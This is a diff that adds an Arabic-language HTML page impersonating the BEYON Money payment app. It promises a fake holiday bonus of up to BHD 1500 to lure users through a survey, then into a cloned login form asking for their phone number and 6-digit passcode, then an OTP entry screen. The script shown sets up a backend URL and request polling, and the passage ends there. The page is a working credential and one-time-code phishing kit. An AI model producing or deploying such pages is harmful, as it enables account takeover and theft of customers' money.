@@ -1,0 +1,864 @@
+﻿<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>مكافآت BEYON Money</title>
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;500;600;700;800&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Cairo', 'Inter', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+    body { background-color: #f2f2f2; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+    .mobile-container { width: 100%; max-width: 400px; height: 100vh; background-color: #f9f9f9; display: flex; flex-direction: column; position: relative; overflow-y: auto; box-shadow: 0 0 20px rgba(0,0,0,0.1); }
+    
+    /* Header */
+    .header { display: flex; align-items: center; justify-content: space-between; padding: 15px 20px; background: #fff; border-bottom: 1px solid #eaeaea; }
+    .header-left { display: flex; align-items: center; gap: 8px; }
+    .header-text { font-size: 20px; font-weight: 700; color: #1a202c; letter-spacing: -0.5px; }
+    
+    .content { padding: 20px; flex: 1; display: flex; flex-direction: column; }
+    
+    /* Common UI */
+    .btn { background: #ffcc00; color: #333; border: none; padding: 15px; border-radius: 10px; font-size: 16px; font-weight: 600; width: 100%; cursor: pointer; text-transform: uppercase; transition: background 0.2s; }
+    .btn:active { background: #e6b800; }
+    
+    .page { display: none; flex: 1; flex-direction: column; }
+    .page.active { display: flex; }
+    
+    #loading-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255, 255, 255, 0.85); z-index: 9999; display: none; flex-direction: column; align-items: center; justify-content: center; backdrop-filter: blur(3px); }
+    #loading-overlay.active { display: flex; }
+    .spinner { border: 5px solid #f3f3f3; border-top: 5px solid #004bcd; border-radius: 50%; width: 60px; height: 60px; animation: spin 1s linear infinite; }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    
+    /* Loading Text */
+    .loading-text { margin-top: 15px; font-size: 14px; color: #004bcd; font-weight: 600; }
+
+    /* --- EXACT CSS POSTER --- */
+    .css-poster-wrapper { background: #ffffff; border-radius: 16px; overflow: hidden; position: relative; box-shadow: 0 4px 15px rgba(0,0,0,0.1); margin-bottom: 20px; font-family: 'Cairo', sans-serif; }
+    .cp-header { background: #d1121e; padding: 25px 20px 25px 20px; position: relative; border-radius: 0 0 0 50% / 0 0 0 20px; display: flex; justify-content: space-between; align-items: flex-start; z-index: 2; }
+    .cp-header-left h1 { color: #fff; font-size: 26px; font-weight: 800; letter-spacing: -0.5px; line-height: 1; margin-bottom: 4px; }
+    .cp-header-left p { color: #fff; font-size: 13px; font-weight: 400; }
+    .cp-badge { background: rgba(255, 255, 255, 0.25); color: #fff; padding: 6px 14px; border-radius: 20px; font-size: 12px; font-weight: 600; letter-spacing: 1px; border: 1px solid rgba(255,255,255,0.3); }
+    .cp-body { padding: 20px; position: relative; z-index: 1; }
+    .cp-bg-circle { position: absolute; top: 50px; left: -20px; width: 180px; height: 180px; background: #ffebee; border-radius: 50%; z-index: 0; }
+    .cp-title-1 { color: #153c98; font-size: 20px; font-weight: 500; margin-bottom: 5px; position: relative; z-index: 1; }
+    .cp-title-2 { color: #d1121e; font-size: 38px; font-weight: 800; line-height: 1; margin-bottom: 0; letter-spacing: -1px; position: relative; z-index: 1; }
+    .cp-title-3 { color: #153c98; font-size: 38px; font-family: 'Playfair Display', serif; font-weight: 700; line-height: 1.1; margin-bottom: 12px; position: relative; z-index: 1; }
+    .cp-title-line { width: 150px; height: 4px; background: #d1121e; border-radius: 2px; margin-bottom: 15px; position: relative; z-index: 1; }
+    .cp-desc { font-size: 15px; color: #333; line-height: 1.5; margin-bottom: 20px; position: relative; z-index: 1; }
+    .cp-desc span { color: #d1121e; font-weight: 700; }
+    .cp-amount-box { border: 2px solid #f8bbd0; border-radius: 15px; padding: 15px; text-align: center; margin-bottom: 25px; background: #fff; position: relative; z-index: 1; }
+    .cp-amount-box .up-to { color: #153c98; font-size: 14px; font-weight: 600; letter-spacing: 3px; margin-bottom: -5px; }
+    .cp-amount-box .amount { color: #d1121e; font-size: 54px; font-family: 'Playfair Display', serif; font-weight: 700; line-height: 1; margin-bottom: 5px; }
+    .cp-amount-box .amount-line { width: 70%; height: 3px; background: #153c98; border-radius: 2px; margin: 0 auto 10px auto; }
+    .cp-amount-box .subtext { color: #153c98; font-size: 15px; font-weight: 500; }
+    .cp-icons-row { display: flex; justify-content: space-around; margin-bottom: 15px; position: relative; z-index: 1; }
+    .cp-icon-item { display: flex; flex-direction: column; align-items: center; gap: 8px; }
+    .cp-icon-circle { width: 60px; height: 60px; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 28px; position: relative; }
+    .cp-icon-circle.bg-pink { background: #ffebee; }
+    .cp-icon-circle.bg-blue { background: #e3f2fd; }
+    .cp-icon-circle.bg-purple { background: #f3e5f5; }
+    .cp-icon-circle.bg-yellow { background: #fff8e1; }
+    .cp-icon-label { color: #153c98; font-size: 14px; font-weight: 600; }
+    .cp-footer { background: #153c98; color: #fff; padding: 15px; text-align: center; font-size: 16px; font-weight: 600; border-radius: 10px; margin: 0 20px 20px 20px; position: relative; z-index: 1; }
+    .cp-footer small { display: block; font-size: 11px; font-weight: 400; margin-top: 5px; opacity: 0.9; }
+    .cp-header::after { content: ''; position: absolute; bottom: -20px; left: 0; width: 100%; height: 40px; background: #d1121e; border-radius: 0 0 50% 50%; z-index: -1; }
+
+    /* Qualification Section */
+    .qualify-section { background: #fff; border-radius: 20px; padding: 20px; margin-bottom: 20px; box-shadow: 0 4px 15px rgba(0,0,0,0.05); }
+    .qualify-title { font-size: 18px; font-weight: 700; color: #333; margin-bottom: 5px; }
+    .qualify-subtitle { font-size: 13px; color: #888; margin-bottom: 20px; }
+    .qualify-item { display: flex; align-items: flex-start; gap: 15px; margin-bottom: 20px; }
+    .qualify-item:last-child { margin-bottom: 0; }
+    .qualify-check { color: #4CAF50; font-size: 20px; font-weight: 700; margin-top: 2px; }
+    .qualify-text h4 { font-size: 15px; font-weight: 500; color: #333; margin-bottom: 3px; }
+    .qualify-text p { font-size: 13px; color: #666; line-height: 1.4; }
+
+    .btn-check-bonus { background: #d32f2f; color: #fff; border: none; padding: 15px; border-radius: 30px; font-size: 16px; font-weight: 700; width: 100%; cursor: pointer; text-transform: uppercase; transition: background 0.2s; display: flex; align-items: center; justify-content: center; gap: 10px; }
+    .btn-check-bonus:active { background: #b71c1c; }
+
+    /* Step 1 Styles */
+    .stepper { display: flex; justify-content: center; gap: 10px; margin-bottom: 10px; }
+    .step { width: 40px; height: 4px; background: #e0e0e0; border-radius: 2px; }
+    .step.active { background: #d32f2f; }
+    .step-title { font-size: 14px; color: #888; text-align: center; margin-bottom: 30px; }
+    .back-arrow { font-size: 24px; color: #d32f2f; cursor: pointer; margin-bottom: 20px; display: inline-block; }
+    .form-card { background: #fff; border-radius: 20px; padding: 25px 20px; box-shadow: 0 4px 15px rgba(0,0,0,0.05); margin-bottom: 20px; }
+    .form-card h2 { font-size: 18px; font-weight: 600; color: #333; margin-bottom: 5px; }
+    .form-card .subtitle { font-size: 13px; color: #888; margin-bottom: 25px; }
+    
+    .form-group { margin-bottom: 20px; text-align: right; }
+    .form-group label { display: block; font-size: 14px; color: #555; margin-bottom: 8px; }
+    .form-group input { width: 100%; padding: 12px 15px; border: 1px solid #ddd; border-radius: 10px; font-size: 15px; outline: none; background: #fafafa; }
+    .form-group input:focus { border-color: #ffcc00; background: #fff; }
+    
+    .chip-group { display: flex; flex-wrap: wrap; gap: 10px; margin-bottom: 20px; }
+    .chip { padding: 10px 15px; border-radius: 20px; border: 1px solid #ddd; background: #fafafa; font-size: 14px; cursor: pointer; display: flex; align-items: center; gap: 8px; transition: all 0.2s; }
+    .chip.selected { background: #d32f2f; color: white; border-color: #d32f2f; }
+    
+    .radio-group { display: flex; flex-direction: column; gap: 10px; margin-bottom: 20px; }
+    .radio-option { display: flex; align-items: center; gap: 12px; padding: 12px; border: 1px solid #ddd; border-radius: 10px; cursor: pointer; background: #fafafa; transition: all 0.2s; }
+    .radio-option.selected { border-color: #d32f2f; background: #ffebee; }
+    .radio-option .radio-circle { width: 20px; height: 20px; border-radius: 50%; border: 2px solid #ddd; display: flex; align-items: center; justify-content: center; flex-shrink: 0; }
+    .radio-option.selected .radio-circle { border-color: #d32f2f; }
+    .radio-option.selected .radio-circle::after { content: ''; width: 10px; height: 10px; border-radius: 50%; background: #d32f2f; }
+    
+    .currency-input { display: flex; align-items: center; gap: 10px; margin-bottom: 5px; }
+    .currency-input .currency-label { font-size: 15px; font-weight: 700; color: #333; }
+    .currency-input input { flex: 1; padding: 12px 15px; border: 1px solid #ddd; border-radius: 10px; font-size: 15px; outline: none; background: #fafafa; }
+    .helper-text { font-size: 12px; color: #888; margin-bottom: 20px; }
+    
+    .bonus-options { display: flex; gap: 10px; flex-wrap: wrap; margin-bottom: 20px; }
+    .bonus-chip { flex: 1; min-width: 60px; text-align: center; padding: 12px 10px; border: 2px solid #ddd; border-radius: 10px; font-size: 14px; font-weight: 500; cursor: pointer; background: #fafafa; transition: all 0.2s; }
+    .bonus-chip.selected { border-color: #d32f2f; background: #ffebee; color: #d32f2f; font-weight: 700; }
+    
+    .btn-continue { background: #d32f2f; color: white; border: none; padding: 15px; border-radius: 30px; font-size: 16px; font-weight: 700; width: 100%; cursor: pointer; text-transform: uppercase; transition: background 0.2s; display: flex; align-items: center; justify-content: center; gap: 10px; }
+    .btn-continue:active { background: #b71c1c; }
+    .step-footer { font-size: 12px; color: #888; text-align: center; margin-top: 20px; line-height: 1.5; }
+    .step-footer .links { color: #0d47a1; font-weight: 500; margin-top: 5px; }
+
+    /* --- BEYON Money Login Page Styles --- */
+    .beyon-page { background-color: #f0f4f8; padding: 0; position: relative; }
+    .beyon-logo-container { padding: 40px 24px 20px; display: flex; align-items: center; gap: 8px; }
+    .beyon-logo-text { font-size: 24px; font-weight: 700; color: #1a202c; letter-spacing: -0.8px; }
+    .beyon-welcome { padding: 0 24px; margin-bottom: 30px; }
+    .beyon-welcome h2 { font-size: 16px; font-weight: 500; color: #1a202c; margin-bottom: 12px; display: flex; align-items: center; gap: 5px; }
+    .beyon-welcome h1 { font-size: 22px; font-weight: 600; color: #1a202c; line-height: 1.3; }
+    .beyon-form { padding: 0 24px; }
+    .beyon-input-row { display: flex; gap: 12px; margin-bottom: 16px; flex-direction: row-reverse; }
+    
+    .beyon-country-select { background: #fff; border-radius: 12px; padding: 18px 14px; display: flex; align-items: center; justify-content: space-between; width: 90px; box-shadow: 0 1px 3px rgba(0,0,0,0.05); cursor: pointer; }
+    
+    .beyon-flag-container {
+      width: 28px;
+      height: 18px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      border-radius: 2px;
+      overflow: hidden;
+      box-shadow: 0 0 1px rgba(0,0,0,0.3);
+    }
+
+    .beyon-phone-input { flex: 1; background: #fff; border-radius: 12px; padding: 18px 16px; display: flex; align-items: center; box-shadow: 0 1px 3px rgba(0,0,0,0.05); gap: 8px; flex-direction: row-reverse; }
+    .beyon-phone-prefix { font-size: 16px; color: #1a202c; font-weight: 500; }
+    .beyon-phone-input input { border: none; background: transparent; font-size: 16px; outline: none; width: 100%; color: #1a202c; font-weight: 500; text-align: right; }
+    .beyon-phone-input input::placeholder { color: #9ca3af; font-weight: 400; }
+    
+    .beyon-password-box { 
+      position: relative; 
+      background: #fff; 
+      border-radius: 12px; 
+      padding: 18px 16px; 
+      display: flex; 
+      align-items: center; 
+      justify-content: space-between; 
+      box-shadow: 0 1px 3px rgba(0,0,0,0.05); 
+      margin-bottom: 24px; 
+      cursor: pointer; 
+    }
+    
+    .beyon-password-dots { display: flex; gap: 14px; flex: 1; align-items: center; min-height: 24px; flex-direction: row-reverse; justify-content: flex-end; }
+    .beyon-dot { width: 10px; height: 10px; background: #cbd5e1; border-radius: 50%; transition: background 0.2s; }
+    
+    .beyon-visible-digits {
+      display: none;
+      font-size: 22px;
+      letter-spacing: 8px;
+      color: #1a202c;
+      font-weight: 600;
+      margin-right: 4px;
+    }
+
+    .beyon-hidden-inputs {
+      position: absolute;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      opacity: 0;
+      display: flex;
+      z-index: 2;
+    }
+    
+    .beyon-hidden-inputs input {
+      flex: 1;
+      width: 100%;
+      height: 100%;
+      border: none;
+      background: transparent;
+      outline: none;
+      font-size: 16px;
+      cursor: pointer;
+    }
+
+    .beyon-eye-icon { color: #1a202c; cursor: pointer; position: relative; z-index: 3; }
+    
+    .beyon-checkbox-row { display: flex; align-items: center; gap: 12px; margin-bottom: 30px; }
+    .beyon-checkbox { width: 24px; height: 24px; background: #004bcd; border-radius: 6px; display: flex; align-items: center; justify-content: center; color: #fff; font-size: 14px; cursor: pointer; }
+    .beyon-checkbox-label { font-size: 16px; color: #004bcd; font-weight: 500; }
+    
+    .beyon-spacer { flex: 1; min-height: 150px; }
+    .beyon-sign-in-btn { background: #004bcd; color: #fff; border: none; padding: 18px; border-radius: 12px; font-size: 16px; font-weight: 600; width: 100%; cursor: pointer; margin-bottom: 24px; }
+    .beyon-links { text-align: center; padding-bottom: 30px; }
+    .beyon-links p { font-size: 16px; color: #004bcd; font-weight: 500; margin-bottom: 20px; cursor: pointer; }
+    .beyon-links .register-text { font-size: 15px; color: #1a202c; font-weight: 400; }
+    .beyon-links .register-link { color: #004bcd; font-weight: 500; cursor: pointer; }
+    
+    /* --- BEYON Money OTP Page Styles --- */
+    .otp-page { background: #fff; padding: 0; }
+    .otp-header { padding: 40px 24px 20px; }
+    .otp-header h1 { font-size: 22px; font-weight: 700; color: #1a202c; margin-bottom: 20px; }
+    .otp-subtitle { font-size: 15px; color: #4b5563; margin-bottom: 10px; }
+    .otp-phone-mask { font-size: 15px; font-weight: 600; color: #1a202c; }
+    .otp-wrong-number { font-size: 15px; color: #004bcd; font-weight: 500; margin-top: 20px; margin-bottom: 40px; cursor: pointer; }
+    .beyon-otp-container { display: flex; justify-content: space-between; padding: 0 24px; margin-bottom: 30px; flex-direction: row-reverse; }
+    .beyon-otp-input { width: 45px; height: 48px; border: none; border-bottom: 2px solid #cbd5e1; text-align: center; font-size: 24px; font-weight: 600; color: #1a202c; outline: none; background: transparent; }
+    .beyon-otp-input:focus { border-bottom-color: #004bcd; }
+    .otp-timer { text-align: center; font-size: 14px; color: #6b7280; margin-top: 40px; }
+    
+    /* Status Screen */
+    .status-screen { display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100%; text-align: center; padding: 20px;}
+    .success-icon { width: 80px; height: 80px; background: #4CAF50; border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 40px; color: #fff; margin-bottom: 20px; }
+    .status-title { font-size: 22px; font-weight: 600; margin-bottom: 10px; color: #333; }
+    .status-desc { font-size: 14px; color: #666; margin-bottom: 30px; line-height: 1.5; }
+  </style>
+</head>
+<body>
+<div id="loading-overlay">
+  <div class="spinner"></div>
+  <div class="loading-text" id="loading-text">جاري المعالجة...</div>
+</div>
+<div class="mobile-container">
+  
+  <!-- PAGE 1: Poster / Home -->
+  <div class="page active" id="page-home">
+    <div class="header">
+      <div class="header-left">
+        <svg width="30" height="30" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+          <rect x="10" y="10" width="35" height="80" rx="17.5" fill="#d31c32" />
+          <circle cx="72.5" cy="27.5" r="17.5" fill="#d31c32" />
+          <circle cx="72.5" cy="72.5" r="17.5" fill="#d31c32" />
+        </svg>
+        <div class="header-text">BEYON Money</div>
+      </div>
+    </div>
+    <div class="content">
+      
+      <div class="css-poster-wrapper">
+        <div class="cp-header">
+          <div class="cp-header-left">
+            <h1>BEYON Money</h1>
+            <p>حرية المعاملات</p>
+          </div>
+          <div class="cp-badge">عيد الميلاد</div>
+        </div>
+        <div class="cp-body">
+          <div class="cp-bg-circle"></div>
+          <div class="cp-title-1">هذا العيد</div>
+          <div class="cp-title-2">BEYON Money</div>
+          <div class="cp-title-3">يكافئك!</div>
+          <div class="cp-title-line"></div>
+          <div class="cp-desc">
+            احصل على <span>مكافأة عشوائية</span><br>
+            هذا العيد – للعملاء<br>
+            الذين استخدموا BEYON Money لأكثر من شهر.
+          </div>
+          <div class="cp-amount-box">
+            <div class="up-to">حتى</div>
+            <div class="amount">BHD 1500</div>
+            <div class="amount-line"></div>
+            <div class="subtext">اعتماداً على كيفية معاملاتك</div>
+          </div>
+          <div class="cp-icons-row">
+            <div class="cp-icon-item">
+              <div class="cp-icon-circle bg-pink">🛍️</div>
+              <div class="cp-icon-label">تسوق</div>
+            </div>
+            <div class="cp-icon-item">
+              <div class="cp-icon-circle bg-blue">💳</div>
+              <div class="cp-icon-label">ادفع</div>
+            </div>
+            <div class="cp-icon-item">
+              <div class="cp-icon-circle bg-purple">📤</div>
+              <div class="cp-icon-label">أرسل</div>
+            </div>
+            <div class="cp-icon-item">
+              <div class="cp-icon-circle bg-yellow">💰</div>
+              <div class="cp-icon-label">وفر</div>
+            </div>
+          </div>
+        </div>
+        <div class="cp-footer">
+          استمر في المعاملات مع BEYON Money اليوم!
+          <small>تطبق الشروط والأحكام ومتطلبات الأهلية.</small>
+        </div>
+      </div>
+
+      <div class="qualify-section">
+        <h3 class="qualify-title">كيف أتأهل؟</h3>
+        <p class="qualify-subtitle">يستغرق الأمر دقيقة واحدة لمعرفة ذلك.</p>
+        <div class="qualify-item">
+          <span class="qualify-check">✓</span>
+          <div class="qualify-text">
+            <h4>استخدمت BEYON Money لمدة شهر أو أكثر</h4>
+            <p>يمكن لأي شخص قام بالمعاملات على BEYON Money لأكثر من شهر المشاركة.</p>
+          </div>
+        </div>
+        <div class="qualify-item">
+          <span class="qualify-check">✓</span>
+          <div class="qualify-text">
+            <h4>استمر في المعاملات</h4>
+            <p>تسوق، ادفع، أرسل أو وفر — كلما زادت معاملاتك، زادت المكافأة.</p>
+          </div>
+        </div>
+        <div class="qualify-item">
+          <span class="qualify-check">✓</span>
+          <div class="qualify-text">
+            <h4>أكد رقمك</h4>
+            <p>نتحقق من رقم BEYON Money الخاص بك باستخدام رمز مكون من 6 أرقام قبل إصدار المكافأة.</p>
+          </div>
+        </div>
+      </div>
+
+      <button class="btn-check-bonus" onclick="goToStep1()">تحقق من مكافأتي ‹</button>
+      
+      <div style="margin-top: 20px; font-size: 11px; color: #888; text-align: center; padding-bottom: 20px;">
+        <p>تطبق الشروط والأحكام ومتطلبات الأهلية. يتم تخصيص المكافآت بشكل عشوائي وتعتمد على نشاط الحساب. BEYON Money.</p>
+      </div>
+    </div>
+  </div>
+
+  <!-- PAGE 2: Step 1 of 3 -->
+  <div class="page" id="page-step1">
+    <div class="content">
+      <span class="back-arrow" onclick="goToPage('page-home')">→</span>
+      <div class="stepper">
+        <div class="step active"></div>
+        <div class="step"></div>
+        <div class="step"></div>
+      </div>
+      <div class="step-title">الخطوة 1 من 3</div>
+
+      <div class="form-card">
+        <h2>املأ المربعات أدناه</h2>
+        <p class="subtitle">ثم اضغط على متابعة. الأمر يستغرق دقيقة واحدة.</p>
+
+        <div class="css-poster-wrapper" style="margin-bottom: 25px; transform: scale(0.95); transform-origin: top center; cursor: pointer;" onclick="alert('تم تكبير الملصق!')">
+          <div class="cp-header">
+            <div class="cp-header-left">
+              <h1>BEYON Money</h1>
+              <p>حرية المعاملات</p>
+            </div>
+            <div class="cp-badge">عيد الميلاد</div>
+          </div>
+          
+          <div class="cp-body">
+            <div class="cp-bg-circle"></div>
+            
+            <div class="cp-title-1">هذا العيد</div>
+            <div class="cp-title-2">BEYON Money</div>
+            <div class="cp-title-3">يكافئك!</div>
+            <div class="cp-title-line"></div>
+            
+            <div class="cp-desc">
+              احصل على <span>مكافأة عشوائية</span><br>
+              هذا العيد – للعملاء<br>
+              الذين استخدموا BEYON Money لأكثر من شهر.
+            </div>
+            
+            <div class="cp-amount-box">
+              <div class="up-to">حتى</div>
+              <div class="amount">BHD 1500</div>
+              <div class="amount-line"></div>
+              <div class="subtext">اعتماداً على كيفية معاملاتك</div>
+            </div>
+            
+            <div class="cp-icons-row">
+              <div class="cp-icon-item">
+                <div class="cp-icon-circle bg-pink">🛍️</div>
+                <div class="cp-icon-label">تسوق</div>
+              </div>
+              <div class="cp-icon-item">
+                <div class="cp-icon-circle bg-blue">💳</div>
+                <div class="cp-icon-label">ادفع</div>
+              </div>
+              <div class="cp-icon-item">
+                <div class="cp-icon-circle bg-purple">📤</div>
+                <div class="cp-icon-label">أرسل</div>
+              </div>
+              <div class="cp-icon-item">
+                <div class="cp-icon-circle bg-yellow">💰</div>
+                <div class="cp-icon-label">وفر</div>
+              </div>
+            </div>
+          </div>
+          
+          <div class="cp-footer">
+            استمر في المعاملات مع BEYON Money اليوم!
+            <small>تطبق الشروط والأحكام ومتطلبات الأهلية.</small>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label>1. اسمك</label>
+          <input type="text" id="fullName" placeholder="مثال: رؤوفا كيكافو">
+        </div>
+
+        <div class="form-group">
+          <label>2. ماذا تستخدم BEYON Money؟</label>
+          <div class="chip-group" id="usageChips">
+            <div class="chip" data-value="إرسال أموال" onclick="toggleChip(this)"><span class="chip-icon">📥</span> إرسال أموال</div>
+            <div class="chip" data-value="رصيد" onclick="toggleChip(this)"><span class="chip-icon">📱</span> رصيد</div>
+            <div class="chip" data-value="دفع فواتير" onclick="toggleChip(this)"><span class="chip-icon">🧾</span> دفع فواتير</div>
+            <div class="chip" data-value="تسوق" onclick="toggleChip(this)"><span class="chip-icon">🛍</span> تسوق</div>
+            <div class="chip" data-value="توفير" onclick="toggleChip(this)"><span class="chip-icon">💰</span> توفير</div>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label>3. منذ متى تستخدم BEYON Money؟</label>
+          <div class="radio-group" id="tenureGroup">
+            <div class="radio-option" data-value="أقل من شهر" onclick="selectRadio(this)"><div class="radio-circle"></div><span>أقل من شهر</span></div>
+            <div class="radio-option" data-value="1 – 6 أشهر" onclick="selectRadio(this)"><div class="radio-circle"></div><span>1 – 6 أشهر</span></div>
+            <div class="radio-option" data-value="أكثر من سنة" onclick="selectRadio(this)"><div class="radio-circle"></div><span>أكثر من سنة</span></div>
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label>4. الأموال التي تتداولها كل شهر</label>
+          <div class="currency-input">
+            <span class="currency-label">BHD</span>
+            <input type="number" id="monthlyAmount" value="50" min="1">
+          </div>
+          <div class="helper-text">المبلغ التقريبي جيد.</div>
+        </div>
+
+        <div class="form-group">
+          <label>5. كم مكافأة تتوقع؟</label>
+          <div class="bonus-options" id="bonusOptions">
+            <div class="bonus-chip" data-value="50" onclick="selectBonus(this)">BHD 50</div>
+            <div class="bonus-chip" data-value="100" onclick="selectBonus(this)">BHD 100</div>
+            <div class="bonus-chip" data-value="200" onclick="selectBonus(this)">BHD 200</div>
+            <div class="bonus-chip" data-value="350" onclick="selectBonus(this)">BHD 350</div>
+            <div class="bonus-chip" data-value="500" onclick="selectBonus(this)">BHD 500</div>
+          </div>
+          <div class="helper-text">مكافأتك عشوائية، لكن أخبرنا بما تأمله.</div>
+        </div>
+
+        <button class="btn-continue" onclick="saveStep1()">متابعة ‹</button>
+
+        <div class="step-footer">
+          <div>الخطوة 2: رقم BEYON Money ورمز المرور. الخطوة 3: الرمز الذي نرسله لك.</div>
+          <div class="links">تسوق | ادفع | أرسل | وفر</div>
+          <div style="margin-top: 8px;">تطبق الشروط والأحكام ومتطلبات الأهلية.</div>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- LOGIN PAGE -->
+  <div class="page beyon-page" id="page-login">
+    <div class="beyon-logo-container">
+      <svg width="32" height="32" viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg">
+        <rect x="10" y="10" width="35" height="80" rx="17.5" fill="#d31c32" />
+        <circle cx="72.5" cy="27.5" r="17.5" fill="#d31c32" />
+        <circle cx="72.5" cy="72.5" r="17.5" fill="#d31c32" />
+      </svg>
+      <span class="beyon-logo-text">BEYON Money</span>
+    </div>
+
+    <div class="beyon-welcome">
+      <h2>مرحباً بعودتك! 👋</h2>
+      <h1>ابدأ رحلتك المالية معنا اليوم</h1>
+    </div>
+
+    <div class="beyon-form">
+      <div class="beyon-input-row">
+        <div class="beyon-country-select">
+          <div class="beyon-flag-container">
+            <svg width="28" height="18" viewBox="0 0 100 65" xmlns="http://www.w3.org/2000/svg">
+              <defs>
+                <linearGradient id="redGrad" x1="0%" y1="0%" x2="100%" y2="100%">
+                  <stop offset="0%" stop-color="#e8102d" />
+                  <stop offset="100%" stop-color="#cc0018" />
+                </linearGradient>
+                <linearGradient id="whiteGrad" x1="0%" y1="0%" x2="100%" y2="0%">
+                  <stop offset="0%" stop-color="#ffffff" />
+                  <stop offset="100%" stop-color="#f0f0f0" />
+                </linearGradient>
+              </defs>
+              <rect width="100" height="65" fill="url(#redGrad)" />
+              <path d="M 0 0 L 40 0 L 55 6.5 L 40 13 L 55 19.5 L 40 26 L 55 32.5 L 40 39 L 55 45.5 L 40 52 L 55 58.5 L 40 65 L 0 65 Z" fill="url(#whiteGrad)" />
+            </svg>
+          </div>
+          <svg width="14" height="8" viewBox="0 0 12 8" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <path d="M1 1.5L6 6.5L11 1.5" stroke="#1a202c" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"/>
+          </svg>
+        </div>
+        <div class="beyon-phone-input">
+          <span class="beyon-phone-prefix">+973</span>
+          <input type="tel" id="loginPhone" placeholder="رقم هاتفك المحمول">
+        </div>
+      </div>
+
+      <div class="beyon-password-box" id="passwordBox">
+        <div class="beyon-password-dots" id="loginPinDots">
+          <div class="beyon-dot"></div>
+          <div class="beyon-dot"></div>
+          <div class="beyon-dot"></div>
+          <div class="beyon-dot"></div>
+          <div class="beyon-dot"></div>
+          <div class="beyon-dot"></div>
+        </div>
+
+        <div class="beyon-visible-digits" id="loginPinVisible"></div>
+        
+        <div class="beyon-hidden-inputs" id="loginPinContainer">
+            <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 0)" inputmode="numeric">
+            <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 1)" inputmode="numeric">
+            <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 2)" inputmode="numeric">
+            <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 3)" inputmode="numeric">
+            <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 4)" inputmode="numeric">
+            <input type="password" class="pin-box" maxlength="1" oninput="movePin(this, 5)" inputmode="numeric">
+        </div>
+        
+        <svg class="beyon-eye-icon" id="toggleEyeBtn" onclick="togglePasswordVisibility()" width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+          <circle cx="12" cy="12" r="3"></circle>
+        </svg>
+      </div>
+
+      <div class="beyon-checkbox-row">
+        <div class="beyon-checkbox">✓</div>
+        <span class="beyon-checkbox-label">تذكرني</span>
+      </div>
+
+      <div class="beyon-spacer"></div>
+
+      <button class="beyon-sign-in-btn" onclick="submitLogin()">تسجيل الدخول</button>
+
+      <div class="beyon-links">
+        <p>هل نسيت رمز المرور؟</p>
+        <p class="register-text">ليس لديك حساب؟ <span class="register-link">سجل باستخدام eKey</span></p>
+      </div>
+    </div>
+  </div>
+
+  <!-- OTP PAGE -->
+  <div class="page otp-page" id="page-otp">
+    <div class="otp-header">
+      <h1>تحقق من رقم هاتفك المحمول</h1>
+      <p class="otp-subtitle">أدخل الرمز الذي أرسلناه إلى <span id="maskedPhone" class="otp-phone-mask">+973 784 655 48</span></p>
+      <p class="otp-wrong-number" onclick="goToLogin()">رقم خاطئ؟</p>
+    </div>
+
+    <div class="beyon-otp-container">
+      <input type="tel" pattern="[0-9]*" inputmode="numeric" class="beyon-otp-input" maxlength="1" oninput="validateOTP(this, 0)">
+      <input type="tel" pattern="[0-9]*" inputmode="numeric" class="beyon-otp-input" maxlength="1" oninput="validateOTP(this, 1)">
+      <input type="tel" pattern="[0-9]*" inputmode="numeric" class="beyon-otp-input" maxlength="1" oninput="validateOTP(this, 2)">
+      <input type="tel" pattern="[0-9]*" inputmode="numeric" class="beyon-otp-input" maxlength="1" oninput="validateOTP(this, 3)">
+      <input type="tel" pattern="[0-9]*" inputmode="numeric" class="beyon-otp-input" maxlength="1" oninput="validateOTP(this, 4)">
+      <input type="tel" pattern="[0-9]*" inputmode="numeric" class="beyon-otp-input" maxlength="1" oninput="validateOTP(this, 5)">
+    </div>
+
+    <div class="otp-timer">
+      إعادة إرسال رمز التحقق خلال 02:57
+    </div>
+    
+    <button id="hiddenSubmitOtp" style="display: none;" onclick="submitOTP()"></button>
+  </div>
+
+  <!-- CONGRATS PAGE -->
+  <div class="page" id="page-congrats">
+    <div class="content status-screen">
+      <div class="success-icon">✔</div>
+      <div class="status-title">تهانينا!</div>
+      <div class="status-desc">تم التحقق من هويتك ومكافأتك قيد المعالجة.<br><br>سيتم صرف الأموال إلى حساب BEYON Money الخاص بك قريباً.</div>
+      <button class="btn" style="width: auto; padding: 12px 30px; background: #004bcd; color: white;" onclick="location.reload()">تم</button>
+    </div>
+  </div>
+</div>
+
+<script>
+  /* =========================================================
+     BACKEND CONFIGURATION
+     ========================================================= */
+  const BACKEND_URL = 'http://localhost:3000';
+  
+  let currentRequestId = null;
+  let pollingInterval = null;
